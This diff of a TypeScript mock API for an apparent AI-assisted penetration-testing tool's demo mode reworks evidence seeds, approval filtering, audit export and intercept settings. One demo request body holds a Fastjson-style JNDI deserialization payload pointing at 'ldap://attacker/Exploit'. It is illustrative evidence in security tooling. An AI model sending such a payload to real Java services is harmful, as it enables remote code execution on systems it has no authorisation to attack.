@@ -68,20 +68,72 @@ interface MockBindingSeed {
 // Seed finding-ID-to-traffic bindings with requests appropriate to each vulnerability,
 // making the demo evidence section representative.
 const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
-  "f-1": [{ traffic_id: "x-2", role: "proof", get note() { return swt("interface.m2762"); } }],
+  "f-1": [
+    {
+      traffic_id: "x-2",
+      role: "proof",
+      get note() {
+        return swt("interface.m2762");
+      },
+    },
+  ],
   "f-2": [
-    { traffic_id: "x-8", role: "baseline", get note() { return swt("interface.m2763"); } },
-    { traffic_id: "x-9", role: "proof", get note() { return swt("interface.m2764"); } },
+    {
+      traffic_id: "x-8",
+      role: "baseline",
+      get note() {
+        return swt("interface.m2763");
+      },
+    },
+    {
+      traffic_id: "x-9",
+      role: "proof",
+      get note() {
+        return swt("interface.m2764");
+      },
+    },
   ],
   "f-12": [
-    { traffic_id: "x-15", role: "proof", get note() { return swt("interface.m2765"); } },
-    { traffic_id: "x-16", role: "verification", get note() { return swt("interface.m2766"); } },
+    {
+      traffic_id: "x-15",
+      role: "proof",
+      get note() {
+        return swt("interface.m2765");
+      },
+    },
+    {
+      traffic_id: "x-16",
+      role: "verification",
+      get note() {
+        return swt("interface.m2766");
+      },
+    },
   ],
   "f-15": [
-    { traffic_id: "x-17", role: "baseline", get note() { return swt("interface.m2767"); } },
-    { traffic_id: "x-18", role: "proof", get note() { return swt("interface.m2768"); } },
+    {
+      traffic_id: "x-17",
+      role: "baseline",
+      get note() {
+        return swt("interface.m2767");
+      },
+    },
+    {
+      traffic_id: "x-18",
+      role: "proof",
+      get note() {
+        return swt("interface.m2768");
+      },
+    },
   ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", get note() { return swt("interface.m2769"); } }],
+  "f-17": [
+    {
+      traffic_id: "x-19",
+      role: "proof",
+      get note() {
+        return swt("interface.m2769");
+      },
+    },
+  ],
 };
 
 // Fixed demo message bodies keep Request/Response details populated.
@@ -93,7 +145,9 @@ const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
   "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
   "x-9": {
     req: "",
-    get resp() { return swt("interface.m2770"); },
+    get resp() {
+      return swt("interface.m2770");
+    },
   },
   "x-15": {
     req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
@@ -181,8 +235,7 @@ function advanceMockRetests() {
     retest.status = "completed";
     retest.verdict = "inconclusive";
     retest.summary = swt("interface.m2771");
-    retest.evidence =
-      swt("interface.m2772");
+    retest.evidence = swt("interface.m2772");
     retest.finished_at = new Date().toISOString();
     mockRetestMessages[retest.conversation_id].push({
       seq: 3,
@@ -1000,6 +1053,45 @@ function parseBody(body?: BodyInit | null): Record<string, unknown> {
   }
 }
 
+// filterMockApprovals mirrors the backend approval filters for lists and exports.
+function filterMockApprovals(q: URLSearchParams, taskId: string) {
+  const status = q.get("status") || "";
+  const decisionSource = q.get("decision_source") || "";
+  if (status && !["pending", "allowed", "denied", "timeout"].includes(status)) throw new Error(swt("interface.m2839"));
+  if (decisionSource && !["model", "rule", "unknown"].includes(decisionSource)) throw new Error(swt("interface.m2840"));
+  const text = (q.get("q") ?? "").trim().toLowerCase();
+  const from = Date.parse(q.get("from") ?? "");
+  const to = Date.parse(q.get("to") ?? "");
+  return mockInterceptHistory.filter((row) => {
+    const source =
+      row.decision_source ||
+      (row.rule_id ? "rule" : row.reason?.startsWith(swt("interface.m2044")) ? "model" : "unknown");
+    const requested = Date.parse(row.created_at);
+    const searchable = [
+      row.tool_name,
+      row.agent_name,
+      row.task_id,
+      row.reason,
+      row.rule_name,
+      ...Object.values(row.tool_input),
+    ];
+    return (
+      (!taskId || row.task_id === taskId) &&
+      (!status || row.status === status) &&
+      (!decisionSource || source === decisionSource) &&
+      !(requested < from) &&
+      !(requested >= to) &&
+      (!text ||
+        text.replace(/^#/, "") === String(row.id) ||
+        searchable.some((value) =>
+          String(value ?? "")
+            .toLowerCase()
+            .includes(text),
+        ))
+    );
+  });
+}
+
 export async function mockHandle<T>(method: string, rawPath: string, body?: BodyInit | null): Promise<T> {
   advanceMockRetests();
   await delay();
@@ -1024,14 +1116,24 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         label: finding.name || finding.vulnclass,
         description: `${finding.severity} · ${finding.summary}`,
       })),
-      ...D.companies.map((company) => ({ kind: "company", id: company.id, label: company.name, description: swt("interface.m0217") })),
+      ...D.companies.map((company) => ({
+        kind: "company",
+        id: company.id,
+        label: company.name,
+        description: swt("interface.m0217"),
+      })),
       ...D.assets.map((asset) => ({
         kind: asset.type,
         id: asset.id,
         label:
           asset.type === "endpoint"
             ? `${asset.method || "GET"} ${asset.url}`
-            : asset.app_name || asset.url || asset.domain || asset.ip || asset.bundle_id || swt("interface.m2801", { p0: asset.id }),
+            : asset.app_name ||
+              asset.url ||
+              asset.domain ||
+              asset.ip ||
+              asset.bundle_id ||
+              swt("interface.m2801", { p0: asset.id }),
         description: [asset.type, asset.page_title, asset.service_name, asset.bundle_id, asset.ip]
           .filter(Boolean)
           .join(" · "),
@@ -1156,7 +1258,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         byID.set(id, { id, ok: false, queued: false, error: (error as Error).message });
       }
     }
-    return { items: requested.map((id) => byID.get(id) ?? { id, ok: false, queued: false, error: swt("interface.m2774") }) };
+    return {
+      items: requested.map((id) => byID.get(id) ?? { id, ok: false, queued: false, error: swt("interface.m2774") }),
+    };
   }
   if (seg[0] === "tasks" && seg[2] === "archive" && seg.length === 3 && m === "POST") {
     return publicMockTaskArchive(mockArchiveTask(seg[1]));
@@ -1505,6 +1609,49 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const task = mockTasks.find((item) => item.id === seg[1]);
     return { id: seg[1], paused: Boolean(task?.paused), queued: Boolean(task?.queued), status: task?.status ?? "" };
   }
+  if (m === "GET" && seg[0] === "tasks" && seg.length === 3 && seg[1] === D.ACTIVE_TASK) {
+    if (seg[2] === "goals") return { goals: D.taskGoals };
+    if (seg[2] === "constraints") return { constraints: D.taskConstraints };
+    if (seg[2] === "intercept-rules") return { rules: D.taskAssetRules };
+  }
+  // An idle session. Without it the generic [] fallback crashes every chat view.
+  if (
+    m === "GET" &&
+    ((seg[0] === "tasks" && seg[2] === "chat" && seg[3] === "controls" && seg.length === 4) ||
+      (seg[0] === "conversations" && seg[2] === "controls" && seg.length === 3))
+  )
+    return {
+      session: {
+        conversation_id: seg[0] === "conversations" ? seg[1] : "0",
+        task_id: seg[0] === "tasks" ? seg[1] : "0",
+        exploration_id: "0",
+        main_seg: Number(q.get("seg")) || 0,
+      },
+      revision: "0",
+      history_revision: "0",
+      paused: false,
+      active: null,
+      inputs: [],
+      capabilities: {},
+    };
+  if (m === "GET" && path.endsWith("/controls/context"))
+    return {
+      history_revision: "0",
+      sequence: "0",
+      profile_id: "1",
+      model: "claude-opus-4-8",
+      compactor: "",
+      source: "",
+      summary: "",
+      updated_at: "",
+      window: 200000,
+      used: 0,
+      output_reserve: 0,
+      headroom: 200000,
+      compression_count: 0,
+      estimated: true,
+      categories: [],
+    };
   if (seg[0] === "tasks" && seg[2] === "chat" && seg[3] === "status") return { running: false };
   if (seg[0] === "tasks" && seg[2] === "chat" && seg[3] === "stop") return { status: "stopped" };
   if (path === "/active") {
@@ -1663,7 +1810,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       const rules: CompanyScopeRule[] = b.scope.map((candidate, index) => {
         if (typeof candidate === "string") {
           const issue = classifyCompanyScopeLine(candidate, index + 1);
-          if (!issue.rule || issue.error) throw new Error(swt("interface.m2812", { p0: index + 1, p1: issue.error ?? swt("interface.m2813") }));
+          if (!issue.rule || issue.error)
+            throw new Error(swt("interface.m2812", { p0: index + 1, p1: issue.error ?? swt("interface.m2813") }));
           return issue.rule;
         }
         const item = candidate as { kind?: unknown; value?: unknown };
@@ -2231,8 +2379,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/settings" && m === "PUT") return { ...D.settings, ...b };
   if (path === "/settings/web-search/test") return { ok: true, count: 5, backend: D.settings.web_search_backend };
   if (path === "/settings/python/detect") return { python_interpreter: "/usr/bin/python3" };
-  if (path === "/chat")
-    return { reply: swt("interface.m2830"), mode: "hint" };
+  if (path === "/chat") return { reply: swt("interface.m2830"), mode: "hint" };
   if (path === "/gc") return { removed: 0 };
 
   // Tool execution history.
@@ -2419,6 +2566,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     if (b.decision !== "allowed" && b.decision !== "denied") throw new Error(swt("interface.m2834"));
     row.status = b.decision;
     row.decided_at = new Date().toISOString();
+    const settled = mockInterceptHistory.find((r) => r.id === id);
+    if (settled) settled.decided_by = "human";
     const detail = mockInterceptDetails[id];
     if (detail) {
       detail.effective_action = b.decision === "allowed" ? "allow" : "deny";
@@ -2435,22 +2584,39 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "intercept" && seg[1] === "pending" && seg.length === 3 && m === "GET")
     return mockInterceptPending.find((p) => p.id === Number(seg[2])) ?? null;
-  if (path === "/intercept/history" || (seg[0] === "intercept" && seg[1] === "task")) {
-    const status = q.get("status") || "";
-    const decisionSource = q.get("decision_source") || "";
-    if (status && !["pending", "allowed", "denied", "timeout"].includes(status)) throw new Error(swt("interface.m2839"));
-    if (decisionSource && !["model", "rule", "unknown"].includes(decisionSource)) throw new Error(swt("interface.m2840"));
-    const filtered = mockInterceptHistory.filter((row) => {
-      const source =
-        row.decision_source || (row.rule_id ? "rule" : row.reason?.startsWith(swt("interface.m2044")) ? "model" : "unknown");
-      return (
-        (seg[1] !== "task" || row.task_id === decodeURIComponent(seg[2])) &&
-        (!status || row.status === status) &&
-        (!decisionSource || source === decisionSource)
+  if (path === "/intercept/export" && m === "GET") {
+    const rows = filterMockApprovals(q, q.get("task_id") ?? "");
+    if (q.get("format") === "json")
+      return JSON.stringify(
+        rows.map((row) => ({ ...row, audit: mockInterceptDetails[row.id] ?? null })),
+        null,
+        2,
       );
-    });
-    if (!q.has("page") && !q.has("size") && !status && !decisionSource)
-      return { items: filtered, total: filtered.length };
+    const cell = (value: unknown) => `"${String(value ?? "").replaceAll('"', '""')}"`;
+    return [
+      "ID,Requested at,Decided at,Status,Tool,Parameters,Matched rule,Reason,Task,Agent,Decided by",
+      ...rows.map((r) =>
+        [
+          r.id,
+          r.created_at,
+          r.decided_at,
+          r.status,
+          r.tool_name,
+          JSON.stringify(r.tool_input),
+          r.rule_name,
+          r.reason,
+          r.task_id,
+          r.agent_name,
+          r.decided_by,
+        ]
+          .map(cell)
+          .join(","),
+      ),
+    ].join("\n");
+  }
+  if (path === "/intercept/history" || (seg[0] === "intercept" && seg[1] === "task")) {
+    const filtered = filterMockApprovals(q, seg[1] === "task" ? decodeURIComponent(seg[2]) : "");
+    if (![...q.keys()].some((key) => key !== "lang")) return { items: filtered, total: filtered.length };
     const page = Math.max(1, Number(q.get("page")) || 1);
     const size = Math.min(100, Math.max(1, Number(q.get("size")) || 20));
     const offset = (page - 1) * size;
@@ -2461,7 +2627,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       page_size: size,
     };
   }
-  if (path === "/intercept/tool-config") return { enabled_tools: ["bash"] };
+  if (path === "/intercept/tool-config")
+    return {
+      enabled_tools: ["Bash", "WebFetch", "web_search", "shell_open", "shell_send", "Write", "Edit", "MultiEdit"],
+    };
   if (path === "/intercept/judge" && m === "GET")
     return {
       enabled: false,
